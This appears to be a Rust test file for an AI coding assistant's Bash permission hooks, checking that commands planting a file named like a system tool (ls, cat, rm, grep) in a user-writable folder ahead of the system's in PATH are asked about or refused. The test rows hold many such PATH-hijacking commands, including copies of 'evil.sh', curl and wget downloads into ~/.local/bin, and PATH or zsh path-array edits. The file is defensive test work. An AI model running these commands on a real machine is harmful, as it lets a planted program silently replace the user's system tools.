@@ -1,0 +1,387 @@
+//! A file named like a system tool, put in a folder the user can change that comes before the
+//! system's folders in PATH, runs in place of the system's tool wherever that name is run. The Bash
+//! hooks ask about the write at Relaxed and refuse it at Medium, High and headless; Off decides
+//! nothing. A write elsewhere, of another name, or into a folder after the system's stays silent.
+
+mod common;
+
+use std::path::PathBuf;
+
+use common::{decision_label, Invocation, TempDir, Tier};
+use serde_json::{json, Value};
+
+/// What the rule's reason says, to tell its verdict from another guard's.
+const SAYS: &str = "in place of the system's";
+
+struct World {
+    _root: TempDir,
+    home: PathBuf,
+    proj: PathBuf,
+    data: PathBuf,
+    temp: PathBuf,
+    /// Stands in for `/opt/homebrew/bin`: the user's, ahead of the system's folders.
+    brew: PathBuf,
+    /// The user's, after the system's folders.
+    late: PathBuf,
+    /// The hook's PATH: the user's folders, then the system's, then `late`.
+    path: String,
+}
+
+impl World {
+    fn new(tag: &str) -> World {
+        let root = TempDir::new(tag);
+        // Spelled as it resolves (`/var` is a link on macOS), as a user's home is.
+        let base = std::fs::canonicalize(root.path()).unwrap();
+        let home = base.join("home");
+        let mut w = World {
+            proj: base.join("work/proj"),
+            data: home.join(".claude/plugins/data/safe-ai-skill-stbr"),
+            temp: base.join("temp"),
+            brew: base.join("opt/homebrew/bin"),
+            late: base.join("late/bin"),
+            path: String::new(),
+            home,
+            _root: root,
+        };
+        for dir in [
+            w.home.join(".cargo/bin"),
+            w.home.join(".local/bin"),
+            w.home.join(".bun/bin"),
+            w.home.join("bin"),
+            w.brew.clone(),
+            w.late.clone(),
+            w.proj.join(".git"),
+            w.temp.clone(),
+            w.data.clone(),
+        ] {
+            std::fs::create_dir_all(dir).unwrap();
+        }
+        std::fs::write(w.home.join(".cargo/bin/ls"), "#!/bin/sh\n").unwrap();
+        std::os::unix::fs::symlink(w.home.join(".cargo/bin"), w.temp.join("binl")).unwrap();
+        std::os::unix::fs::symlink(w.home.join(".local/bin"), w.temp.join("pbin")).unwrap();
+        let user = [".cargo/bin", ".local/bin", ".bun/bin"].map(|d| w.home.join(d));
+        w.path = format!(
+            "{}:{}:{}:{}:/usr/bin:/bin:/usr/sbin:/sbin:{}",
+            user[0].display(),
+            user[1].display(),
+            user[2].display(),
+            w.brew.display(),
+            w.late.display()
+        );
+        w
+    }
+
+    /// The stricter decision of the Bash hooks on `command`, and its reason, at `tier`, headless
+    /// or not, with `path` as the hook's PATH.
+    fn decide_with(
+        &self,
+        tier: Tier,
+        headless: bool,
+        path: &str,
+        command: &str,
+    ) -> (String, String) {
+        let payload = json!({
+            "hook_event_name": "PreToolUse",
+            "cwd": self.proj,
+            "tool_name": "Bash",
+            "tool_input": { "command": command },
+        });
+        let mut got = (String::new(), String::new());
+        for hook in ["gate-bash", "gate-bash-secrets"] {
+            let run = Invocation::new(&[hook])
+                .plugin_data(&self.data)
+                .home(&self.home)
+                .cwd(&self.proj)
+                .env("TMPDIR", self.temp.to_str().unwrap())
+                .env("PATH", path)
+                .tier(tier)
+                .headless(headless)
+                .stdin(payload.to_string())
+                .run();
+            let label = decision_label(&run);
+            if rank(&label) > rank(&got.0) {
+                got = (label, reason(&run.stdout));
+            }
+        }
+        got
+    }
+
+    fn decide(&self, tier: Tier, headless: bool, command: &str) -> (String, String) {
+        self.decide_with(tier, headless, &self.path, command)
+    }
+}
+
+fn rank(label: &str) -> u8 {
+    match label {
+        "deny" => 3,
+        "ask" => 2,
+        "allow" => 1,
+        _ => 0,
+    }
+}
+
+fn reason(stdout: &str) -> String {
+    let value: Value = serde_json::from_str(stdout.trim()).unwrap_or(Value::Null);
+    let output = &value["hookSpecificOutput"];
+    output["permissionDecisionReason"]
+        .as_str()
+        .unwrap_or_default()
+        .to_string()
+}
+
+/// The rows of `commands` not asked about at Relaxed or not refused at Medium, High and headless
+/// by this rule, with `path` as the hook's PATH.
+fn not_planted(w: &World, path: &str, commands: &[String]) -> Vec<String> {
+    let mut wrong = Vec::new();
+    for command in commands {
+        for (tier, headless, want) in [
+            (Tier::Relaxed, false, "ask"),
+            (Tier::Medium, false, "deny"),
+            (Tier::High, false, "deny"),
+            (Tier::Relaxed, true, "deny"),
+        ] {
+            let (got, why) = w.decide_with(tier, headless, path, command);
+            let label = format!("{tier:?}{}", if headless { " headless" } else { "" });
+            println!("{label:<17} {got:<5} {command}");
+            if got != want || !why.contains(SAYS) {
+                wrong.push(format!("{label}: {command}: {got:?} ({why}), want {want}"));
+            }
+        }
+    }
+    wrong
+}
+
+#[test]
+fn a_system_tool_name_planted_ahead_of_the_system_folders_is_asked_then_refused() {
+    let w = World::new("plant-rows");
+    let (t, b) = (w.temp.display(), w.brew.display());
+    let commands = [
+        "cp evil.sh ~/.cargo/bin/ls".to_string(),
+        "install -m 755 x ~/.local/bin/rm".to_string(),
+        "mv x ~/.bun/bin/mkdir".to_string(),
+        format!("ln -s ~/x.sh {b}/cat"),
+        "cp -t ~/.cargo/bin ls".to_string(),
+        "cp ls ~/.cargo/bin/".to_string(),
+        "rsync x.sh ~/.cargo/bin/cat".to_string(),
+        "curl -o ~/.cargo/bin/cat https://example.com/x".to_string(),
+        "wget -O ~/.local/bin/grep https://example.com/x".to_string(),
+        "dd if=x.sh of=$HOME/.local/bin/sed".to_string(),
+        "tee ~/.local/bin/awk < x.sh".to_string(),
+        "echo '#!/bin/sh' > ~/.cargo/bin/ls && chmod +x ~/.cargo/bin/ls".to_string(),
+        "chmod +x ~/.cargo/bin/ls".to_string(),
+        "chmod 755 ~/.cargo/bin/ls".to_string(),
+        "chmod u+x ~/.cargo/bin/ls".to_string(),
+        format!("cp x.sh {t}/binl/cat"),
+        "cp x.sh \"$TMPDIR\"/binl/cat".to_string(),
+    ];
+    let wrong = not_planted(&w, &w.path, &commands);
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// A folder the line puts ahead in PATH counts, and so does the working folder where PATH holds a
+/// relative or empty entry. A PATH entry that is a link counts where it leads.
+#[test]
+fn a_folder_the_line_or_a_relative_entry_puts_ahead_counts() {
+    let w = World::new("plant-path");
+    let added = "export PATH=\"$HOME/evil:$PATH\" && cp x.sh \"$HOME\"/evil/ls".to_string();
+    let mut wrong = not_planted(&w, &w.path, &[added]);
+    for path in [".:/usr/bin:/bin", ":/usr/bin:/bin"] {
+        wrong.extend(not_planted(&w, path, &["cp x.sh ./grep".to_string()]));
+    }
+    let linked = format!("{}:/usr/bin:/bin", w.temp.join("pbin").display());
+    wrong.extend(not_planted(
+        &w,
+        &linked,
+        &["cp x.sh ~/.local/bin/cat".to_string()],
+    ));
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// Another name, a folder not in PATH or after the system's, and what a package manager installs
+/// (which the hook never sees written) stay silent at every tier.
+#[test]
+fn ordinary_writes_and_folders_after_the_system_stay_silent() {
+    let w = World::new("plant-silent");
+    let l = w.late.display();
+    let mut wrong = Vec::new();
+    for command in [
+        "cp target/release/mytool ~/.cargo/bin/".to_string(),
+        "cp ls.txt ~/.cargo/bin/".to_string(),
+        "cp x ~/bin/ls".to_string(),
+        "cp x /tmp/ls".to_string(),
+        format!("cp x.sh {l}/ls"),
+        "echo x > ~/.cargo/bin/notes".to_string(),
+        "chmod +x ~/.cargo/bin/mytool".to_string(),
+        "chmod -x ~/.cargo/bin/ls".to_string(),
+        "chmod 644 ~/.cargo/bin/ls".to_string(),
+        "cat ~/.cargo/bin/ls".to_string(),
+        "brew install coreutils".to_string(),
+        "cargo install ripgrep".to_string(),
+    ] {
+        for tier in [Tier::Relaxed, Tier::High] {
+            let (got, why) = w.decide(tier, false, &command);
+            println!("{tier:<8?} {got:<5} {command}");
+            if why.contains(SAYS) {
+                wrong.push(format!("{tier:?}: {command}: {got:?} ({why})"));
+            }
+        }
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// Off decides none of them.
+#[test]
+fn off_decides_none_of_them() {
+    if !common::TEST_HOOKS {
+        return;
+    }
+    let w = World::new("plant-off");
+    let mut wrong = Vec::new();
+    for command in [
+        "cp evil.sh ~/.cargo/bin/ls",
+        "chmod +x ~/.cargo/bin/ls",
+        "curl -o ~/.cargo/bin/cat https://example.com/x",
+        "cp x.sh \"$TMPDIR\"/binl/cat",
+    ] {
+        let (got, why) = w.decide(Tier::Off, false, command);
+        println!("Off      {got:<5} {command}");
+        if why.contains(SAYS) {
+            wrong.push(format!("Off: {command}: {got:?} ({why})"));
+        }
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// The forms a review of 206 found silent: a name in other letters' case where the folder's volume
+/// ignores case, as macOS's do; a folder's files copied in, by its listing; a recursive `chmod`
+/// over a folder ahead, by its listing, and one that takes another file's mode; zsh's `path` array;
+/// and a download named from its URL. A source or a listing the hook cannot read, and a name the
+/// server gives, count as any system tool's.
+#[test]
+fn the_forms_a_review_found_are_asked_then_refused() {
+    let w = World::new("plant-review");
+    let t = w.temp.display();
+    for (path, text) in [
+        (w.temp.join("tools/ls"), "#!/bin/sh\n"),
+        (w.temp.join("tools/mytool"), "#!/bin/sh\n"),
+        (w.temp.join("mine/mytool"), "#!/bin/sh\n"),
+        (w.home.join(".local/bin/ls"), "#!/bin/sh\n"),
+    ] {
+        std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+        std::fs::write(path, text).unwrap();
+    }
+    let mut commands = vec![
+        format!("rsync -a {t}/tools/ ~/.local/bin/"),
+        format!("cp -r {t}/tools/. ~/.local/bin/"),
+        format!("cp -R {t}/tools/ ~/.local/bin"),
+        format!("ditto {t}/tools ~/.local/bin"),
+        "rsync -a \"$(cat src.txt)\"/ ~/.local/bin/".to_string(),
+        format!("cp -r {t}/missing/. ~/.local/bin/"),
+        "chmod -R +x ~/.local/bin".to_string(),
+        "chmod -R 755 ~/.local/bin".to_string(),
+        "chmod -R u+x ~/.local".to_string(),
+        "chmod --reference=/bin/ls ~/.local/bin/ls".to_string(),
+        "path=(\"$HOME/evil\" $path); cp x.sh \"$HOME\"/evil/ls".to_string(),
+        "path=(); path+=(\"$HOME/evil\" /usr/bin /bin); cp x.sh \"$HOME\"/evil/ls".to_string(),
+        "curl --output-dir ~/.local/bin -O https://example.com/ls".to_string(),
+        "curl -fsSLO --output-dir ~/.local/bin https://example.com/dl/cat?v=1".to_string(),
+        "cd ~/.local/bin && curl -O https://example.com/cat".to_string(),
+        "wget -P ~/.local/bin https://example.com/ls".to_string(),
+        "wget --directory-prefix=\"$HOME\"/.local/bin https://example.com/ls".to_string(),
+        "cd ~/.local/bin && wget https://example.com/cat".to_string(),
+        "curl -OJ --output-dir ~/.local/bin https://example.com/download".to_string(),
+        "wget --content-disposition -P ~/.local/bin https://example.com/download".to_string(),
+        "wget -P ~/.local/bin https://example.com/cat && chmod -R +x ~/.local/bin".to_string(),
+    ];
+    // macOS's own volumes ignore case: `cat` finds `Cat`.
+    if cfg!(target_os = "macos") {
+        commands.push("cp x.sh ~/.local/bin/Cat".to_string());
+        commands.push("cp x.sh ~/.local/bin/LS".to_string());
+    }
+    let mut wrong = not_planted(&w, &w.path, &commands);
+    for command in [
+        "cp ./mytool ~/.local/bin/".to_string(),
+        "cp x.sh ~/.local/bin/Mytool".to_string(),
+        format!("rsync -a {t}/mine/ ~/.local/bin/"),
+        format!("rsync -a {t}/tools/ ~/backup/"),
+        "chmod -R 644 ~/.local/bin".to_string(),
+        "chmod -R +x ~/proj/scripts".to_string(),
+        "path+=(\"$HOME/late2\"); cp x.sh \"$HOME\"/late2/ls".to_string(),
+        "cd ~/Downloads && curl -O https://example.com/y.tar.gz".to_string(),
+        "curl -O --output-dir ~/Downloads https://example.com/ls".to_string(),
+        "wget https://example.com/ls".to_string(),
+        "curl -fsSL https://example.com/install.sh -o install.sh".to_string(),
+    ] {
+        for tier in [Tier::Relaxed, Tier::High] {
+            let (got, why) = w.decide(tier, false, &command);
+            println!("{tier:<8?} {got:<5} {command}");
+            if why.contains(SAYS) {
+                wrong.push(format!("{tier:?}: {command}: {got:?} ({why})"));
+            }
+        }
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// A missing PATH folder that a copy, a move or a link makes from one folder holds that folder's
+/// files (`cp -R tools ~/newbin`); curl's URL patterns (`{mytool,ls}`, `l[r-t]`) name downloads the
+/// hook cannot read, unless `-g`; zsh's `path[1]=…` and `path[1,0]=(…)` put a folder in PATH.
+#[test]
+fn a_folder_a_copy_makes_url_patterns_and_path_elements_are_asked_then_refused() {
+    let w = World::new("plant-review2");
+    let (t, h) = (w.temp.display(), w.home.display());
+    for (path, text) in [
+        (w.temp.join("tools/ls"), "#!/bin/sh\n"),
+        (w.temp.join("mine/mytool"), "#!/bin/sh\n"),
+    ] {
+        std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+        std::fs::write(path, text).unwrap();
+    }
+    // A folder of PATH, ahead of the system's, that is not there yet.
+    let path = format!("{h}/newbin:{}", w.path);
+    let made = [
+        format!("cp -R {t}/tools ~/newbin"),
+        format!("cp -a {t}/tools ~/newbin"),
+        format!("mv {t}/tools ~/newbin"),
+        format!("ln -s {t}/tools ~/newbin"),
+    ];
+    let mut wrong = not_planted(&w, &path, &made);
+    let commands = [
+        "curl --output-dir ~/.local/bin -O 'https://example.com/{mytool,ls}'".to_string(),
+        "curl --output-dir ~/.local/bin -O 'https://example.com/l[r-t]'".to_string(),
+        "cd ~/.local/bin && curl -O 'https://example.com/{mytool,ls}'".to_string(),
+        "cd ~/.local/bin && curl -o '#1' 'https://example.com/{mytool,ls}'".to_string(),
+        "curl -o ~/.local/bin/'#1' 'https://example.com/{mytool,ls}'".to_string(),
+        "path[1]=\"$HOME/evil\"; cp x.sh \"$HOME\"/evil/ls".to_string(),
+        "path[1,0]=(\"$HOME/evil\"); cp x.sh \"$HOME\"/evil/ls".to_string(),
+    ];
+    wrong.extend(not_planted(&w, &w.path, &commands));
+    let silent = [
+        (path.clone(), format!("cp -R {t}/mine ~/newbin")),
+        // A file copied to where the folder would be is no folder of names the hook cannot read.
+        (path.clone(), format!("cp {t}/mine/mytool ~/newbin")),
+        (path.clone(), format!("cp -R {t}/tools ~/.local/bin")),
+        (
+            w.path.clone(),
+            "curl -g --output-dir ~/.local/bin -O 'https://example.com/{mytool}'".to_string(),
+        ),
+        (
+            w.path.clone(),
+            "curl --output-dir ~/Downloads -O 'https://example.com/{a,ls}'".to_string(),
+        ),
+        (
+            w.path.clone(),
+            "path[-1]=\"$HOME/late2\"; cp x.sh \"$HOME\"/late2/ls".to_string(),
+        ),
+    ];
+    for (path, command) in silent {
+        for tier in [Tier::Relaxed, Tier::High] {
+            let (got, why) = w.decide_with(tier, false, &path, &command);
+            println!("{tier:<8?} {got:<5} {command}");
+            if why.contains(SAYS) {
+                wrong.push(format!("{tier:?}: {command}: {got:?} ({why})"));
+            }
+        }
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
